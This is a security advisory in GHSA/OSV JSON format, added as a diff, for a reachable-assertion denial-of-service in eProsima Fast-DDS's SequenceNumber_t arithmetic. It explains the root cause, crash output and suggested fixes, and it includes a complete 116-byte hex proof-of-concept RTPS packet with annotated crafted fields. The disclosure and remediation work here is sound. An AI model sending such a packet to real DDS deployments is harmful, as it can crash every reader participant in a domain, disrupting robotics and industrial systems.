@@ -1,0 +1,35 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-6m2p-wjv5-386v",
+  "modified": "2026-11-30T09:15:18Z",
+  "published": "2026-11-30T09:15:18Z",
+  "summary": "[Bug] SIGABRT: assertion failure in `SequenceNumber_t::operator+` when processing HEARTBEAT with `lastSN.high = INT32_MAX` — all readers crash simultaneously",
+  "details": "# [Bug] SIGABRT: assertion failure in `SequenceNumber_t::operator+` when processing HEARTBEAT with `lastSN.high = INT32_MAX` — all readers crash simultaneously\r\n\r\n**Repository:** https://github.com/eProsima/Fast-DDS  \r\n**Component:** `include/fastdds/rtps/common/SequenceNumber.hpp`  \r\n**Version:** Fast-DDS v3.5.0  \r\n**Severity:** High — a single unauthenticated RTPS HEARTBEAT message can crash all reachable FastDDS reader participants simultaneously  \r\n**CWE:** CWE-617: Reachable Assertion\r\n\r\n## Summary\r\n\r\nA FastDDS participant that receives an RTPS HEARTBEAT submessage containing an extreme `lastSN` value (specifically `lastSN.high = INT32_MAX = 0x7FFFFFFF`) will abort with a failed assertion inside `SequenceNumber_t::operator+`. Because the HEARTBEAT is broadcast over the DDS domain, every reader that receives it crashes at the same time.\r\n\r\nThe crash is confirmed across 7 independent reader processes, each generating a core dump with signal 6 (SIGABRT).\r\n\r\n## Root Cause\r\n\r\nThe `operator+` overload for `SequenceNumber_t` is defined in `SequenceNumber.hpp`:\r\n\r\n```cpp\r\n// include/fastdds/rtps/common/SequenceNumber.hpp:258\r\ninline SequenceNumber_t operator +(\r\n        const SequenceNumber_t& seq,\r\n        const uint32_t inc) noexcept\r\n{\r\n    SequenceNumber_t res(seq.high, seq.low + inc);\r\n\r\n    if (res.low < seq.low)\r\n    {\r\n        // Being the type of the parameter an 'uint32_t', the increment of 'high' will be as much as 1.\r\n        assert(std::numeric_limits<decltype(res.high)>::max() > res.high);  // line 267\r\n        ++res.high;\r\n    }\r\n\r\n    return res;\r\n}\r\n```\r\n\r\nWhen a HEARTBEAT arrives with `lastSN = {high=INT32_MAX, low=0xFFFFFFFE}`, FastDDS internally computes `lastSN + N` (e.g., to determine the exclusive upper bound of the sequence range for building an ACKNACK). When `seq.low + N` wraps around (i.e., `res.low < seq.low`), the code tries to increment `high`. The assertion guards against `int32_t` overflow, but if `seq.high` is already `INT32_MAX`, the check `INT32_MAX > INT32_MAX` evaluates to `false`, and `abort()` is called.\r\n\r\nThere is no input validation on the HEARTBEAT's `firstSN`/`lastSN` fields before they are used in arithmetic. Any network peer can provide an arbitrarily large sequence number.\r\n\r\n## Crash Output\r\n\r\nIdentical message across all affected processes:\r\n\r\n```\r\nFastddsFuzz: /path/to/Fast-DDS/include/fastdds/rtps/common/SequenceNumber.hpp:267:\r\neprosima::fastdds::rtps::SequenceNumber_t eprosima::fastdds::rtps::operator+(\r\n    const eprosima::fastdds::rtps::SequenceNumber_t&, uint32_t):\r\nAssertion `std::numeric_limits<decltype(res.high)>::max() > res.high' failed.\r\n```\r\n\r\nExit code: 134 (SIGABRT). Seven core dumps produced, all signal 6.\r\n\r\n## Proof of Concept\r\n\r\nThe following 116-byte RTPS packet contains a DISCOVERY DATA submessage followed by a HEARTBEAT with the crafted sequence numbers. Send it to any FastDDS participant's unicast or multicast RTPS port.\r\n\r\n```\r\n# Full packet (116 bytes, little-endian)\r\n52 54 50 53 02 03 01 0f 01 0f 0e fd 40 24 62 a8\r\n00 00 00 00 09 01 08 00 f1 df 1a 6a 0f 1a 2b 1a\r\n15 05 30 00 00 00 10 00 00 02 00 c7 00 02 00 c2\r\n00 00 00 00 4b 07 00 00 00 01 00 00 01 0f 0e fd\r\n40 24 62 a8 00 00 00 00 00 00 00 01 00 00 00 00\r\n00 00 00 00 07 01 1c 00 00 02 00 c7 00 02 00 c2\r\n00 00 00 00 01 00 00 00 ff ff ff 7f fe ff ff ff\r\n3d 07 00 00\r\n```\r\n\r\nKey fields in the HEARTBEAT submessage (starting at byte 84):\r\n\r\n```\r\n07 01 1c 00         # submessage ID=HEARTBEAT, flags=LE, length=28\r\n00 02 00 c7         # readerEntityId\r\n00 02 00 c2         # writerEntityId\r\n00 00 00 00         # firstSN.high = 0\r\n01 00 00 00         # firstSN.low  = 1         → firstSN = {0, 1}\r\nff ff ff 7f         # lastSN.high  = INT32_MAX  ← crafted\r\nfe ff ff ff         # lastSN.low   = 0xFFFFFFFE ← crafted\r\n3d 07 00 00         # count\r\n```\r\n\r\nUpon processing this HEARTBEAT, FastDDS computes arithmetic on `lastSN` to determine the reply range. When `lastSN.low + N` wraps, the assertion at line 267 fires.\r\n\r\n## Reproducibility\r\n\r\nThe crash was consistently reproduced. All 7 reader participants in the same domain aborted simultaneously within milliseconds of receiving the malformed HEARTBEAT, confirming that the trigger is the incoming packet rather than any local state race.\r\n\r\n## Impact\r\n\r\nCWE-617 (Reachable Assertion). Severity: High.\r\n\r\nAny host on the same DDS domain (or any network path with access to the RTPS UDP port) can abort every reader participant with a single packet. No prior session state or authentication is required. The denial of service is immediate, complete, and affects all readers in the domain at once.\r\n\r\n## Suggested Fix\r\n\r\nTwo complementary changes are recommended.\r\n\r\nFirst, add a range check when deserializing HEARTBEAT submessages to reject sequence numbers that cannot be safely processed:\r\n\r\n```cpp\r\n// In the HEARTBEAT handler, before storing/using firstSN and lastSN:\r\nif (heartbeat.lastSN.high >= std::numeric_limits<int32_t>::max()) {\r\n    // Sequence number would cause overflow in SequenceNumber_t arithmetic.\r\n    return;\r\n}\r\n```\r\n\r\nSecond, replace the hard `assert` in `operator+` with a graceful error path so that a misbehaving remote cannot abort the process even if the validation above is bypassed:\r\n\r\n```cpp\r\ninline SequenceNumber_t operator +(\r\n        const SequenceNumber_t& seq,\r\n        const uint32_t inc) noexcept\r\n{\r\n    SequenceNumber_t res(seq.high, seq.low + inc);\r\n\r\n    if (res.low < seq.low)\r\n    {\r\n        if (res.high >= std::numeric_limits<int32_t>::max())\r\n        {\r\n            return SequenceNumber_t{-1, 0};  // sentinel: return SEQUENCENUMBER_UNKNOWN\r\n        }\r\n        ++res.high;\r\n    }\r\n\r\n    return res;\r\n}\r\n```\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "fastdds"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "last_affected": "3.6.2"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/eProsima/Fast-DDS/security/advisories/GHSA-6m2p-wjv5-386v"
+    }
+  ]
+}
